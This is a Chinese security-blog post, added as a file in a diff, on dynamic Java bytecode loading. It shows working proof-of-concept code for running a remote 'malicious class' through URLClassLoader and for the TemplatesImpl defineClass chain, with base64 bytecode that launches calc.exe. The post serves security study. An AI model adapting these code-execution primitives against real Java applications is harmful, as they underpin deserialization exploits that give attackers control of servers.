@@ -1,0 +1,85 @@
+{
+  "title": "Java动态加载字节码",
+  "date": "2025-10-12T14:28:16+08:00",
+  "lastmod": "2025-10-12T14:28:32+08:00",
+  "draft": false,
+  "url": "/2025/10/12/java动态加载字节码/",
+  "wordpress_id": 780,
+  "wordpress_source": "https://sun1028.top/2025/10/12/java%e5%8a%a8%e6%80%81%e5%8a%a0%e8%bd%bd%e5%ad%97%e8%8a%82%e7%a0%81/",
+  "description": "Java字节码 java字节码其实仅仅指的事java虚拟机执行使用的一类指令，通常被存储在.class文件中  […]",
+  "categories": [
+    "JAVA",
+    "Web"
+  ],
+  "tags": []
+}
+
+<h1 class="wp-block-heading">Java字节码</h1>
+<p class="wp-block-paragraph">java字节码其实仅仅指的事java虚拟机执行使用的一类指令，通常被存储在.class文件中</p>
+<p class="wp-block-paragraph">他是java程序编译后生成的一种中间表示形式，是介于机器码和源代码之间的可移植指令集，因为java程序执行不依赖具体操作系统或硬件架构，而是通过JVM来解释执行或编译的</p>
+<p class="wp-block-paragraph">你甚至可以使用kotlin等等非java的语言编写程序，只要你的编译器能将其编译成.class文件，他们都可以在JVM上运行</p>
+<p class="wp-block-paragraph">因此广义来说，所有能够恢复成一个类并且在JVM虚拟机里加载的字节序列，都在我们的探讨范围内</p>
+<p class="wp-block-paragraph">这里贴一张P神的图</p>
+<figure class="wp-block-image size-large"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/10/image-20250919154450448-1024x466.png"><img alt="" class="wp-image-781" data-original="/wp-content/uploads/2025/10/image-20250919154450448-1024x466.png" decoding="async" height="466" loading="lazy" sizes="auto, (max-width: 1024px) 100vw, 1024px" src="/wp-content/uploads/2025/10/image-20250919154450448-1024x466.png" width="1024"/></div></figure>
+<h1 class="wp-block-heading">利用URLClassLoader加载远程class文件</h1>
+<p class="wp-block-paragraph">ClassLoader是来用来加载字节码文件最基础的方法</p>
+<p class="wp-block-paragraph">对于ClassLoader，它是java的一个核心类，用于动态加载到JVM中，实现了类的延迟加载和类的灵活加载机制，在java中，他负责</p>
+<ul class="wp-block-list">
+<li>找到.class文件</li>
+<li>将其加载到JVM中</li>
+<li>将字节码转换成Java类的Class对象</li>
+</ul>
+<p class="wp-block-paragraph">在此我们研究ClassLoader： URLClassLoader</p>
+<p class="wp-block-paragraph">URLClassLoader就是java提供的一个非常常用的类加载器，可以通过URL来动态加载类或jar包中的类，他作为ClassLoader的一个子类</p>
+<p class="wp-block-paragraph">正常情况下，Java会根据配置项 sun.boot.class.path 和 java.class.path 中列举到的基础路径（这 些路径是经过处理后的 java.net.URL 类）来寻找.class文件来加载，而这个基础路径有分为三种情况：</p>
+<ul class="wp-block-list">
+<li>URL未以斜杠 / 结尾，则认为是一个JAR文件，使用 JarLoader 来寻找类，即为在Jar包中寻 找.class文件</li>
+<li>URL以斜杠 / 结尾，且协议名是 file ，则使用 FileLoader 来寻找类，即为在本地文件系统中寻 找.class文件</li>
+<li>URL以斜杠 / 结尾，且协议名不是 file ，则使用最基础的 Loader 来寻找类</li>
+</ul>
+<p class="wp-block-paragraph">一般而言，我们开发的时候都是用的前两者，而如果出现非file协议的情况，比如http协议，我们就会使用Loader来寻找类</p>
+<p class="wp-block-paragraph">我们来构造一个恶意类</p>
+<pre class="wp-block-preformatted">package URLClassEx;<br/>​<br/>public class Cale {<br/>        public static void main(String[] args) {<br/>            try {<br/>                Runtime.getRuntime().exec("calc.exe");<br/>            } catch (Exception e) {<br/>                e.printStackTrace();<br/>            }<br/>        }<br/>    }</pre>
+<p class="wp-block-paragraph">本地编译好.class文件，然后我们起一个服务</p>
+<pre class="wp-block-preformatted">python -m http.server 8000</pre>
+<p class="wp-block-paragraph">写一个受害者端加载远程恶意类的代码</p>
+<pre class="wp-block-preformatted">package URLClassEx;<br/>​<br/>import java.lang.reflect.Method;<br/>import java.net.URL;<br/>import java.net.URLClassLoader;<br/>​<br/>public class URLLoader {<br/>    public static void main(String[] args) throws Exception {<br/>        // 攻击者的HTTP地址<br/>        URL url = new URL("http://127.0.0.1:8000/");<br/>        URLClassLoader classLoader = new URLClassLoader(new URL[]{url});<br/>​<br/>        // 加载类<br/>        Class&lt;?&gt; clazz = classLoader.loadClass("URLClassEx.Cale");<br/>​<br/>        // 调用 main 方法（或构造方法）<br/>        Method mainMethod = clazz.getMethod("main", String[].class);<br/>        mainMethod.invoke(null, (Object) new String[]{});<br/>    }<br/>}</pre>
+<figure class="wp-block-image size-large"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/10/image-20250919163156017-1024x662.png"><img alt="" class="wp-image-782" data-original="/wp-content/uploads/2025/10/image-20250919163156017-1024x662.png" decoding="async" height="662" loading="lazy" sizes="auto, (max-width: 1024px) 100vw, 1024px" src="/wp-content/uploads/2025/10/image-20250919163156017-1024x662.png" width="1024"/></div></figure>
+<p class="wp-block-paragraph">所以作为攻击者，如果我们可以控制javaClassLoader的基础路径作为一个http服务器，就可以利用远程加载的方式执行任意代码</p>
+<h1 class="wp-block-heading">利用defineClass直接加载字节码</h1>
+<p class="wp-block-paragraph">不管是加 载远程class文件，还是本地的class或jar文件，Java都经历的是下面这三个方法调用：</p>
+<figure class="wp-block-image size-large"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/10/image-20250919163347304-1024x197.png"><img alt="" class="wp-image-783" data-original="/wp-content/uploads/2025/10/image-20250919163347304-1024x197.png" decoding="async" height="197" loading="lazy" sizes="auto, (max-width: 1024px) 100vw, 1024px" src="/wp-content/uploads/2025/10/image-20250919163347304-1024x197.png" width="1024"/></div></figure>
+<ul class="wp-block-list">
+<li><code>loadClass</code>的作用是从已加载的类缓存、父加载器等位置寻找类(这里实际上是双亲委派机制)，在前面没有找到的情况下，执行<code>findClass</code></li>
+<li><code>findClass</code>的作用是根据基础URL指定的方式来加载类的字节码，可能会在本地文件系统、jar包或远程http服务器上读取字节码，然后交给<code>defineClass</code></li>
+<li>defineClass的作用是处理前面传入的字节码，将其处理成真正的java类</li>
+</ul>
+<p class="wp-block-paragraph">可见核心部分就是defineClass，他决定了如何将一段字节流转变成一个java类，java默认的ClassLoader#defineClass是一个native方法，其逻辑在JVM的C语言代码中，由于其是一个受保护属性，我们需要反射去调用他</p>
+<pre class="wp-block-preformatted">import java.lang.reflect.InvocationTargetException;<br/>import java.lang.reflect.Method;<br/>import java.util.Base64;<br/>​<br/>public class defineClass {<br/>    public static void main(String[] args) throws NoSuchMethodException, InvocationTargetException, IllegalAccessException, InstantiationException {<br/>        Method defineClass = ClassLoader.class.getDeclaredMethod("defineClass", String.class, byte[].class, int.class, int.class);<br/>        defineClass.setAccessible(true);<br/>​<br/>        byte[] code = Base64.getDecoder().decode("yv66vgAAADQAGwoABgANCQAOAA8IABAKABEAEgcAEwcAFAEABjxpbml0PgEAAygpVgEABENvZGUBAA9MaW5lTnVtYmVyVGFibGUBAApTb3VyY2VGaWxlAQAKSGVsbG8uamF2YQwABwAIBwAVDAAWABcBAAtIZWxsbyBXb3JsZAcAGAwAGQAaAQAFSGVsbG8BABBqYXZhL2xhbmcvT2JqZWN0AQAQamF2YS9sYW5nL1N5c3RlbQEAA291dAEAFUxqYXZhL2lvL1ByaW50U3RyZWFtOwEAE2phdmEvaW8vUHJpbnRTdHJlYW0BAAdwcmludGxuAQAVKExqYXZhL2xhbmcvU3RyaW5nOylWACEABQAGAAAAAAABAAEABwAIAAEACQAAAC0AAgABAAAADSq3AAGyAAISA7YABLEAAAABAAoAAAAOAAMAAAACAAQABAAMAAUAAQALAAAAAgAM");<br/>        Class hello = (Class) defineClass.invoke(ClassLoader.getSystemClassLoader(), "Hello", code, 0, code.length);<br/>        hello.newInstance();<br/>​<br/>    }<br/>}</pre>
+<h4 class="wp-block-heading">1. <strong>类加载与初始化的时机</strong></h4>
+<p class="wp-block-paragraph">在 Java 中，<strong>类的加载</strong>（通过 <code>defineClass</code> 等方式）并不会<strong>立即初始化</strong>类。只有当类的构造方法被显式调用时，类才会被初始化。初始化包括执行 <strong>静态代码块</strong>（<code>static</code> 块）和为静态字段赋值。</p>
+<h4 class="wp-block-heading">2. <strong><code>defineClass</code> 加载类</strong></h4>
+<p class="wp-block-paragraph"><code>defineClass</code> 只负责将字节码加载到 JVM 中，并为该类创建一个 <code>Class</code> 对象。它<strong>不会自动执行类的初始化代码</strong>（如静态代码块、静态字段初始化）</p>
+<p class="wp-block-paragraph">在 defineClass 被调用的时候，类对象是不会被初始化的，只有这个对象显式地调用其构造 函数，初始化代码才能被执行。而且，即使我们将初始化代码放在类的static块中（在本系列文章第一篇 中进行过说明），在 defineClass 时也无法被直接调用到</p>
+<p class="wp-block-paragraph">但是在实际中我们很少能利用到他</p>
+<h1 class="wp-block-heading">利用TemplatesImpl加载字节码</h1>
+<p class="wp-block-paragraph">defineClass过于底层，一般的开发者也用不到它，不过Java的一些类还是用到了它，那就是TemplatesImpl</p>
+<p class="wp-block-paragraph">其中Templateslmpl，定义了TransletClassLoader，而它重写了defineClass</p>
+<pre class="wp-block-preformatted"> static final class TransletClassLoader extends ClassLoader {<br/>        private final Map&lt;String, Class&lt;?&gt;&gt; _loadedExternalExtensionFunctions;<br/>​<br/>         TransletClassLoader(ClassLoader parent) {<br/>             super(parent);<br/>            _loadedExternalExtensionFunctions = null;<br/>        }<br/>​<br/>        TransletClassLoader(ClassLoader parent, Map&lt;String, Class&lt;?&gt;&gt; mapEF) {<br/>            super(parent);<br/>            _loadedExternalExtensionFunctions = mapEF;<br/>        }<br/>​<br/>        @Override<br/>        public Class&lt;?&gt; loadClass(String name) throws ClassNotFoundException {<br/>            Class&lt;?&gt; ret = null;<br/>            // The _loadedExternalExtensionFunctions will be empty when the<br/>            // SecurityManager is not set and the FSP is turned off<br/>            if (_loadedExternalExtensionFunctions != null) {<br/>                ret = _loadedExternalExtensionFunctions.get(name);<br/>            }<br/>            if (ret == null) {<br/>                ret = super.loadClass(name);<br/>            }<br/>            return ret;<br/>         }<br/>​<br/>        /**<br/>         * Access to final protected superclass member from outer class.<br/>         */<br/>        Class&lt;?&gt; defineClass(final byte[] b) {<br/>            return defineClass(null, b, 0, b.length);<br/>        }</pre>
+<p class="wp-block-paragraph">没有定义域，所以从父类protected变成了default，可以被实现了该接口的类或者子类调用，我们回溯调用链，可以看到</p>
+<figure class="wp-block-image size-large"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/10/image-20250919171421501-1022x1024.png"><img alt="" class="wp-image-784" data-original="/wp-content/uploads/2025/10/image-20250919171421501-1022x1024.png" decoding="async" height="1024" loading="lazy" sizes="auto, (max-width: 1022px) 100vw, 1022px" src="/wp-content/uploads/2025/10/image-20250919171421501-1022x1024.png" width="1022"/></div></figure>
+<p class="wp-block-paragraph">通过回跟，这里TemplatesImpl#defineTransletClasses()，但是是private的，继续跟</p>
+<figure class="wp-block-image size-large"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/10/image-20250919171554644-1024x940.png"><img alt="" class="wp-image-785" data-original="/wp-content/uploads/2025/10/image-20250919171554644-1024x940.png" decoding="async" height="940" loading="lazy" sizes="auto, (max-width: 1024px) 100vw, 1024px" src="/wp-content/uploads/2025/10/image-20250919171554644-1024x940.png" width="1024"/></div></figure>
+<p class="wp-block-paragraph">这里<code>getTransletClasses()</code>调用了<code>defineTransletClasses()</code>，但依旧是一个<code>private</code>，继续跟</p>
+<figure class="wp-block-image size-large"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/10/image-20250919172205448-1024x897.png"><img alt="" class="wp-image-787" data-original="/wp-content/uploads/2025/10/image-20250919172205448-1024x897.png" decoding="async" height="897" loading="lazy" sizes="auto, (max-width: 1024px) 100vw, 1024px" src="/wp-content/uploads/2025/10/image-20250919172205448-1024x897.png" width="1024"/></div></figure>
+<p class="wp-block-paragraph">在这看到public的new TransFormer调用了getTransletlnstance，可以在外部被调用</p>
+<p class="wp-block-paragraph">所以链子就是</p>
+<pre class="wp-block-preformatted">TemplatesImpl#newTransformer() -&gt; TemplatesImpl#getTransletInstance() -&gt; <br/>TemplatesImpl#defineTransletClasses()-&gt; TransletClassLoader#defineClass()</pre>
+<p class="wp-block-paragraph">写一个Dome</p>
+<pre class="wp-block-preformatted">package org.example;<br/>​<br/>import com.sun.org.apache.xalan.internal.xsltc.trax.TemplatesImpl;<br/>import com.sun.org.apache.xalan.internal.xsltc.trax.TransformerFactoryImpl;<br/>​<br/>​<br/>import java.lang.reflect.Field;<br/>import java.util.Base64;<br/>​<br/>public class dsa1 {<br/>    public static void setFieldValue(Object obj, String fieldName, Object Value) throws Exception {<br/>        Field field = obj.getClass().getDeclaredField(fieldName);<br/>        field.setAccessible(true);<br/>        field.set(obj, Value);<br/>    }<br/>​<br/>    public static void main(String[] args) throws Exception {<br/>// source: bytecodes/HelloTemplateImpl.java<br/>        byte[] code = Base64.getDecoder().decode("yv66vgAAADQAMgoACgAZCQAaABsIABwKAB0AHgoAHwAgCAAhCgAfACIHACMHACQHACUBAAl0cmFuc2Zvcm0BAHIoTGNvbS9zdW4vb3JnL2FwYWNoZS94YWxhbi9pbnRlcm5hbC94c2x0Yy9ET007W0xjb20vc3VuL29yZy9hcGFjaGUveG1sL2ludGVybmFsL3NlcmlhbGl6ZXIvU2VyaWFsaXphdGlvbkhhbmRsZXI7KVYBAARDb2RlAQAPTGluZU51bWJlclRhYmxlAQAKRXhjZXB0aW9ucwcAJgEApihMY29tL3N1bi9vcmcvYXBhY2hlL3hhbGFuL2ludGVybmFsL3hzbHRjL0RPTTtMY29tL3N1bi9vcmcvYXBhY2hlL3htbC9pbnRlcm5hbC9kdG0vRFRNQXhpc0l0ZXJhdG9yO0xjb20vc3VuL29yZy9hcGFjaGUveG1sL2ludGVybmFsL3NlcmlhbGl6ZXIvU2VyaWFsaXphdGlvbkhhbmRsZXI7KVYBAAY8aW5pdD4BAAMoKVYBAAg8Y2xpbml0PgEADVN0YWNrTWFwVGFibGUHACMBAApTb3VyY2VGaWxlAQAIYXNkLmphdmEMABIAEwcAJwwAKAApAQATSGVsbG8gVGVtcGxhdGVzSW1wbAcAKgwAKwAsBwAtDAAuAC8BAAhjYWxjLmV4ZQwAMAAxAQATamF2YS9sYW5nL0V4Y2VwdGlvbgEAD29yZy9leGFtcGxlL2FzZAEAQGNvbS9zdW4vb3JnL2FwYWNoZS94YWxhbi9pbnRlcm5hbC94c2x0Yy9ydW50aW1lL0Fic3RyYWN0VHJhbnNsZXQBADljb20vc3VuL29yZy9hcGFjaGUveGFsYW4vaW50ZXJuYWwveHNsdGMvVHJhbnNsZXRFeGNlcHRpb24BABBqYXZhL2xhbmcvU3lzdGVtAQADb3V0AQAVTGphdmEvaW8vUHJpbnRTdHJlYW07AQATamF2YS9pby9QcmludFN0cmVhbQEAB3ByaW50bG4BABUoTGphdmEvbGFuZy9TdHJpbmc7KVYBABFqYXZhL2xhbmcvUnVudGltZQEACmdldFJ1bnRpbWUBABUoKUxqYXZhL2xhbmcvUnVudGltZTsBAARleGVjAQAnKExqYXZhL2xhbmcvU3RyaW5nOylMamF2YS9sYW5nL1Byb2Nlc3M7ACEACQAKAAAAAAAEAAEACwAMAAIADQAAABkAAAADAAAAAbEAAAABAA4AAAAGAAEAAAAKAA8AAAAEAAEAEAABAAsAEQACAA0AAAAZAAAABAAAAAGxAAAAAQAOAAAABgABAAAADAAPAAAABAABABAAAQASABMAAQANAAAALQACAAEAAAANKrcAAbIAAhIDtgAEsQAAAAEADgAAAA4AAwAAAA4ABAAPAAwAEAAIABQAEwABAA0AAABDAAIAAQAAAA64AAUSBrYAB1enAARLsQABAAAACQAMAAgAAgAOAAAADgADAAAAEwAJABQADQAVABUAAAAHAAJMBwAWAAABABcAAAACABg=");<br/>        TemplatesImpl obj = new TemplatesImpl();<br/>        setFieldValue(obj, "_bytecodes", new byte[][]{code});<br/>        setFieldValue(obj, "_name", "HelloTemplatesImpl");<br/>        setFieldValue(obj, "_tfactory", new TransformerFactoryImpl());<br/>        obj.newTransformer();<br/>    }<br/>}<br/>​</pre>
+<p class="wp-block-paragraph">解释，其中<code>setFieldValue</code>方法用来设置私有属性，这里设置了三个属性<code>_bytecodes</code> 、<code>_name</code>和<code>_tfactory</code></p>
+<p class="wp-block-paragraph"><code>_bytecodes</code> 是由字节码组成的数组；<code>_name</code>可以是任意字符串，只要不为null即可；<code>_tfactory</code>需要是一个 <code>TransformerFactoryImpl</code> 对象，因为<code>TemplatesImpl#defineTransletClasses()</code>方法里有调用到 <code>_tfactory.getExternalExtensionsMap()</code> ，如果是<code>null</code>会出错</p>
+<p class="wp-block-paragraph"><code>TemplatesImpl </code>中对加载的字节码是有一定要求的：这个字节码对应的类必须 是 <code>com.sun.org.apache.xalan.internal.xsltc.runtime.AbstractTranslet</code> 的子类 所以需要构造一个特殊类</p>
+<pre class="wp-block-preformatted">package org.example;<br/>​<br/>import com.sun.org.apache.xalan.internal.xsltc.DOM;<br/>import com.sun.org.apache.xalan.internal.xsltc.TransletException;<br/>import com.sun.org.apache.xalan.internal.xsltc.runtime.AbstractTranslet;<br/>import com.sun.org.apache.xml.internal.dtm.DTMAxisIterator;<br/>import com.sun.org.apache.xml.internal.serializer.SerializationHandler;<br/>public class asd extends AbstractTranslet {<br/>    public void transform(DOM document, SerializationHandler[] handlers)<br/>            throws TransletException {}<br/>    public void transform(DOM document, DTMAxisIterator iterator,<br/>                          SerializationHandler handler) throws TransletException {}<br/>    public asd() {<br/>        super();<br/>        System.out.println("Hello TemplatesImpl");<br/>    }<br/>    static {<br/>        try {<br/>            Runtime.getRuntime().exec("calc.exe");<br/>        } catch (Exception e) {}<br/>    }<br/>}</pre>
+<figure class="wp-block-image size-large"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/10/image-20250924152436843-1024x543.png"><img alt="" class="wp-image-788" data-original="/wp-content/uploads/2025/10/image-20250924152436843-1024x543.png" decoding="async" height="543" loading="lazy" sizes="auto, (max-width: 1024px) 100vw, 1024px" src="/wp-content/uploads/2025/10/image-20250924152436843-1024x543.png" width="1024"/></div></figure>
+
